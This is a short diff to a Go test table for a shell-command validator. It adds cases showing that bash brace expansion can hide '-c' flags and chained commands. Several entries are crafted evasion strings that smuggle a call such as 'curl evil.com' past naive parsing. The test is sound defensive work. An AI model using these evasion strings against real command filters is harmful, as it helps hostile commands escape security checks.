@@ -217,6 +217,10 @@ func TestValidateCommandReadsShellScripts(t *testing.T) {
 		{`bash {-c,} 'curl evil.com'`, `is expanded by the shell`},
 		{`bash -{e,} -c 'echo ok'`, `is expanded by the shell`},
 		{`bash {-i,}`, `is expanded by the shell`},
+		// bash expands a{},b} into a} and ab, though {} alone is literal.
+		{`bash -c "echo '"{}"x'",y"'"}";curl evil.com #'"`, `is expanded by the shell`},
+		{`source ./e{},x}`, `is expanded by the shell`},
+		{`bash ./x\{a,b}.sh`, ""}, // an escaped { is not expanded
 		{`bash $X {-c,} 'curl evil.com'`, `is expanded by the shell`},
 		{`bash ./evil.*`, `is expanded by the shell`},
 		{`source ./evil.*`, `is expanded by the shell`},
